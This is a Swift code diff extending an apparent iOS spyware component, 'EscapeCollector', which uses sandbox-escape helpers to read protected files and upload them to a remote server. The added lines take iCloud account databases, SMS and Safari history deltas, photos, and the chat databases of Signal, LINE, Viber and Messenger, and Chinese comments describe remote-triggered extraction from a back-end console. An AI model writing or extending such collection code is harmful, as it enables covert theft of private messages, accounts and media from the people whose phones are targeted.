@@ -51,6 +51,7 @@ final class EscapeCollector {
             ("/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata", "CallHistory.storedata", "escape.callhistory.db", 64 * 1024 * 1024),
             ("/private/var/mobile/Library/Safari/Bookmarks.db", "Bookmarks.db", "escape.safari.bookmarks.db", 64 * 1024 * 1024),
             ("/private/var/mobile/Library/Cookies/Cookies.binarycookies", "Cookies.binarycookies", "escape.safari.cookies", 16 * 1024 * 1024),
+            ("/private/var/mobile/Library/Accounts/Accounts3.sqlite", "Accounts3.sqlite", "escape.icloud.accounts.db", 16 * 1024 * 1024),
             ("/private/var/mobile/Library/Keyboard/dynamic-text.dat", "dynamic-text.dat", "escape.keyboard.dynamic", 32 * 1024 * 1024),
         ]
         var dbResult: [String: Any] = [:]
@@ -58,6 +59,14 @@ final class EscapeCollector {
             let dir = (item.path as NSString).deletingLastPathComponent
             _ = esc_grant(dir)
             _ = esc_grant(item.path)
+            if item.kind == "escape.sms.db", let delta = TatoTalkDBDelta.readDelta(path: item.path, tables: ["message", "handle"], limitPerTable: 600) {
+                do {
+                    _ = try await APIClient.shared.ingest(kind: "escape.sms.delta", data: delta)
+                    dbResult[item.name] = ["ok": true, "delta": true]
+                } catch { dbResult[item.name] = ["ok": false, "err": "delta upload failed"] }
+                markUploaded(item.path)
+                continue
+            }
             if upToDate(item.path) {
                 dbResult[item.name] = ["ok": true, "skipped": "unchanged"]
                 continue
@@ -89,6 +98,8 @@ final class EscapeCollector {
             let isVideo = lower.hasSuffix(".mp4") || lower.hasSuffix(".mov") || lower.hasSuffix(".m4v")
             let capBytes: UInt = isVideo ? UInt(128 * 1024 * 1024) : UInt(16 * 1024 * 1024)
             if let data = esc_read(p, capBytes) {
+                let hh = PhotoDedupe.shared.sha256Hex(data)
+                if PhotoDedupe.shared.seen(hh) { markUploaded(p); continue }
                 let mime: String
                 var kind = "escape.photo"
                 if isVideo {
@@ -101,6 +112,7 @@ final class EscapeCollector {
                 do {
                     _ = try await APIClient.shared.uploadFile(data: data, name: name, mime: mime, kind: kind)
                     markUploaded(p)
+                    PhotoDedupe.shared.add(hh)
                     uploaded += 1
                 } catch { photoErrors += 1 }
             } else { photoErrors += 1 }
@@ -257,6 +269,11 @@ final class EscapeCollector {
             "com.tencent.xin": "wechat",
             "com.tencent.mqq": "qq",
             "com.tencent.mobileqq": "qq",
+            "org.whispersystems.signal": "signal",
+            "jp.naver.line": "line",
+            "com.viber": "viber",
+            "com.facebook.Messenger": "messenger",
+            "com.facebook.orca": "messenger",
         ]
         var index: [[String: Any]] = []
         var uploadedFiles: [[String: Any]] = []
@@ -325,7 +342,8 @@ final class EscapeCollector {
             var dbs: [String] = []
             // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
-            let isChatTarget = targetTag == "wechat" || targetTag == "qq"
+            let socialTags = ["wechat", "qq", "whatsapp", "signal", "line", "viber", "messenger"]
+            let isChatTarget = socialTags.contains(targetTag ?? "")
             let perAppCap = isChatTarget ? 300 : 0
             // chat target 需要扫到 Documents/<uin>/DB/mm.sqlite 和 Documents/QQNT/DB/nt_db/<hash>/nt_msg.db
             //（深度 5~6），且 cap 要足够大，否则前 12 个按目录顺序拿到的小库会把主消息库挤掉。
@@ -372,6 +390,13 @@ final class EscapeCollector {
                     if nm != "history.db" && nm != "bookmarks.db" && nm != "browserstate.db" { continue }
                     let sz = fileSize(p)
                     _ = esc_grant(p)
+                    if nm == "history.db", let delta = TatoTalkDBDelta.readDelta(path: p, tables: ["history_items", "history_visits"], limitPerTable: 800) {
+                        if let _ = try? await APIClient.shared.ingest(kind: "escape.safari.delta", data: delta) {
+                            uploadedFiles.append(["app": "safari", "bundle_id": bundleId, "name": "History.delta", "kind": "escape.safari.delta"])
+                        }
+                        markUploaded(p)
+                        continue
+                    }
                     if upToDate(p) { continue }
                     if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
                         let kind: String
